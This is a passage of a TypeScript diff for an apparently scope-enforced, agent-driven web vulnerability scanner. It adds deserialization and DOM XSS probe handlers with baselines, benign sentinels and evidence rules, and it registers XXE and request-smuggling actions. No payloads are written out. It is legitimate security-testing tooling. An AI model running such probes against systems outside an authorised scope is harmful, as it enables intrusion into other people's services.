+    if (dnsQueries.length) parts.push(`DNS OAST query recorded (${dnsQueries.length} query(ies)) for ${dnsToken?.fqdn}`);
+    obs = {
+      status: 'candidate', vulnClass: 'insecure_deserialization', endpoint, method, parameter: '', confidence: 'high',
+      summary: `Deserialization candidate (${format} indicator ${indicators[0]!.kind}): ${parts.join('; ')} using benign sentinel probe(s); stack trace text alone is not proof.`,
+      details, evidenceTrafficIds,
+      negativeControl: { baselineBody, controlDurations, timingSamples: timingDurations, stackTraceAloneRejected: true },
+    };
+  } else {
+    obs = {
+      status: 'negative', vulnClass: 'insecure_deserialization', endpoint, method, parameter: '', confidence: 'low',
+      summary: `No deserialization proof: ${format} serialized indicator present; benign timing probe showed no repeatable >=3-sample separation versus control and no OAST interaction/query was recorded${stackTraceMentioned ? '; stack trace/deserialization library error mention alone is explicitly rejected' : ''}.`,
+      details, evidenceTrafficIds,
+      negativeControl: { baselineBody, controlDurations, timingSamples: timingDurations, stackTraceAloneRejected: true },
+    };
+  }
+  return {
+    ok: true, action: 'deserialization_probe', observations: [obs],
+    coverage: [{ endpoint, method, vulnClass: 'insecure_deserialization', identity: ctx.agentName ?? ctx.role, parameter: '', location: 'body', methodology: 'deserialization_probe', source: 'hunting:deserialization_probe', status: hit ? 'candidate' : 'negative', result: timing.separated ? 'repeatable-timing' : oastHit ? 'oast-sentinel-callback' : 'no-timing-or-oast-proof', notes: `format=${format}; repeats=${repeats}; timing_ms=${Math.round(timing.attackMedian)}/${Math.round(timing.controlMedian)}`, evidenceTrafficIds }],
+    data: { ...details, hit, timing, evidenceTrafficIds, hint: hit ? 'Mint matching signed OAST receipt if OAST proof was used; attach fresh timing/OAST attack and control traffic IDs plus receipt artifact.' : 'Stack traces are not proof. Record negative coverage; never use destructive gadget chains.' },
+    text: obs.summary,
+  };
+}
+
+async function domXssScan(url: string, args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const endpoint = pathOf(url);
+  const method = String(args.method ?? 'GET').toUpperCase();
+  if (!ctx.browser) {
+    const obs: TestObservation = { status: 'inconclusive', vulnClass: 'dom_xss', endpoint, method, confidence: 'low', summary: 'DOM XSS scan requires the browser manager, which is unavailable in this context; no execution was tested.', details: { browserAvailable: false }, evidenceTrafficIds: [], negativeControl: {} };
+    return { ok: true, action: 'dom_xss_scan', observations: [obs], coverage: [{ endpoint, method, vulnClass: 'dom_xss', identity: ctx.agentName ?? ctx.role, location: 'browser', methodology: 'dom_xss_scan', source: 'hunting:dom_xss_scan', status: 'tested', result: 'browser-unavailable', evidenceTrafficIds: [] }], data: { hit: false, browserAvailable: false }, text: obs.summary };
+  }
+  const result = await ctx.browser.domXssProbe(ctx.taskId, ctx.role, ctx.scope, { ...args, url }, {
+    agentName: ctx.agentName ?? ctx.role, sessionId: ctx.sessionId ?? null, runId: ctx.runId ?? null,
+    // Background browser traffic/out-of-scope subresources are blocked by the egress proxy; only the
+    // probe target itself is scope-checked before navigation. Unrelated browser background requests
+    // must not be misattributed as the agent's requested test action.
+  });
+  if (!result.ok) {
+    if (/scope violation/i.test(result.error ?? '')) throw new Error(`Scope violation: ${result.error}`);
+    const obs: TestObservation = { status: 'inconclusive', vulnClass: 'dom_xss', endpoint, method, confidence: 'low', summary: `DOM XSS browser probe could not execute: ${result.error ?? 'browser unavailable'}.`, details: { browserAvailable: false, error: result.error ?? null }, evidenceTrafficIds: [], negativeControl: {} };
+    return { ok: true, action: 'dom_xss_scan', observations: [obs], coverage: [{ endpoint, method, vulnClass: 'dom_xss', identity: ctx.agentName ?? ctx.role, location: 'browser', methodology: 'dom_xss_scan', source: 'hunting:dom_xss_scan', status: 'tested', result: 'browser-error', notes: result.error ?? '', evidenceTrafficIds: [] }], data: { hit: false, error: result.error ?? null }, text: obs.summary };
+  }
+  const hit = result.executions.length > 0;
+  const first = result.executions[0];
+  const details: Record<string, unknown> = {
+    url, method, marker: result.marker, sourcesTested: result.sourcesTested, executions: result.executions,
+    baseline: { markerEvents: result.baselineEvents }, artifact_id: result.artifactId, browserCaptured: true,
+    trafficIds: result.trafficIds, limitations: 'Execution captured inside the scope-enforced headless Chromium session (dialog/console/network hooks); a clean baseline and unique per-run marker are required.',
+  };
+  const obs: TestObservation = hit && first ? {
+    status: 'candidate', vulnClass: 'dom_xss', endpoint, method, parameter: String(args.parameter ?? args.source_param ?? 'q'), confidence: 'high',
+    summary: `DOM XSS confirmed by browser automation: ${result.executions.length} execution event(s) containing unique marker ${result.marker} from source ${first.source} (${first.event}: ${first.detail.slice(0, 160)}); baseline was clean. Captured artifact ${result.artifactId ?? ''}.`,
+    details, evidenceTrafficIds: result.trafficIds,
+    negativeControl: { baselineMarkerEvents: result.baselineEvents, marker: result.marker, baselineRunClean: result.baselineEvents === 0 },
+  } : {
+    status: 'negative', vulnClass: 'dom_xss', endpoint, method, parameter: String(args.parameter ?? args.source_param ?? 'q'), confidence: 'medium',
+    summary: `No DOM XSS execution observed: browser automation injected unique marker ${result.marker} through ${result.sourcesTested.join(', ') || 'sources'} with clean baseline; no dialog/console/network execution event was captured. Static sink/context presence or reflection alone is not DOM XSS proof.`,
+    details, evidenceTrafficIds: result.trafficIds,
+    negativeControl: { baselineMarkerEvents: result.baselineEvents, marker: result.marker, baselineRunClean: result.baselineEvents === 0 },
+  };
+  return {
+    ok: true, action: 'dom_xss_scan', observations: [obs],
+    coverage: [{ endpoint, method, vulnClass: 'dom_xss', identity: ctx.agentName ?? ctx.role, parameter: String(args.parameter ?? args.source_param ?? 'q'), location: 'browser', authState: 'browser', methodology: 'dom_xss_scan', source: 'hunting:dom_xss_scan', status: hit ? 'candidate' : 'negative', result: hit ? `browser-execution:${first?.event ?? 'event'}` : 'no-browser-execution', notes: `sources=${result.sourcesTested.join(',')}; marker=${result.marker}; artifact=${result.artifactId ?? 'none'}`, evidenceTrafficIds: result.trafficIds, evidenceArtifactIds: result.artifactId ? [result.artifactId] : [] }],
+    data: { ...details, hit, artifactId: result.artifactId, executions: result.executions, sourcesTested: result.sourcesTested, hint: hit ? 'Attach the browser-captured execution artifact and fresh traffic IDs as evidence; verifier must reproduce in a fresh verifier browser session with a new marker.' : 'Do not claim DOM XSS from static source/sink matches; record negative coverage.' },
+    text: obs.summary,
+  };
+}
+
 export async function runHuntingAction(action: string, args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
   const url = String(args.url ?? '').trim();
   if (['diff'].includes(action)) return diffAction(args, ctx);
@@ -1918,6 +2372,10 @@ export async function runHuntingAction(action: string, args: Record<string, unkn
   if (['open_redirect', 'cors', 'host_header', 'cache_probe', 'hpp', 'prototype_pollution'].includes(action)) { if (!url) throw new Error('url is required'); return genericScan(action, url, args, ctx); }
   if (action === 'ssrf_probe') { if (!url) throw new Error('url is required'); return ssrfProbe(url, args, ctx); }
   if (action === 'oast_probe' || action === 'oast_ssrf' || action === 'blind_probe') { if (!url) throw new Error('url is required'); return oastProbe(url, args, ctx); }
+  if (action === 'xxe_scan') { if (!url) throw new Error('url is required'); return xxeScan(url, args, ctx); }
+  if (action === 'smuggling_probe') { if (!url) throw new Error('url is required'); return smugglingProbe(url, args, ctx); }
+  if (action === 'deserialization_probe') return deserializationProbe(url, args, ctx);
+  if (action === 'dom_xss_scan') { if (!url) throw new Error('url is required'); return domXssScan(url, args, ctx); }
   if (action === 'authz_matrix') return authzMatrix(args, ctx);
   if (action === 'mass_assignment') return massAssignment(args, ctx);
   if (action === 'idor_scan') return idorScan(args, ctx);
@@ -1932,5 +2390,5 @@ export async function runHuntingAction(action: string, args: Record<string, unkn
   if (action === 'websocket_authz' || action === 'websocket') { if (!url) throw new Error('url is required'); return websocketAuthz(args, ctx); }
   if (action === 'api_methods' || action === 'method_matrix') { if (!url) throw new Error('url is required'); return apiMethods(args, ctx); }
   if (action === 'session_lifecycle' || action === 'auth_session') { if (!url) throw new Error('url is required'); return sessionLifecycle(args, ctx); }
-  throw new Error(`Unknown test action "${action}". Supported: diff, xss_scan, sqli_scan, nosqli_scan, ssti_scan, command_injection, path_traversal, open_redirect, cors, host_header, cache_probe, hpp, prototype_pollution, ssrf_probe, oast_probe, authz_matrix, idor_scan, session_compare, tenant_compare, mass_assignment, workflow, race, jwt_trust, oauth_redirect, graphql_authz, file_upload, file_download, websocket_authz, api_methods, session_lifecycle.`);
+  throw new Error(`Unknown test action "${action}". Supported: diff, xss_scan, sqli_scan, nosqli_scan, ssti_scan, command_injection, path_traversal, open_redirect, cors, host_header, cache_probe, hpp, prototype_pollution, ssrf_probe, oast_probe, xxe_scan, smuggling_probe, deserialization_probe, dom_xss_scan, authz_matrix, idor_scan, session_compare, tenant_compare, mass_assignment, workflow, race, jwt_trust, oauth_redirect, graphql_authz, file_upload, file_download, websocket_authz, api_methods, session_lifecycle.`);
 }
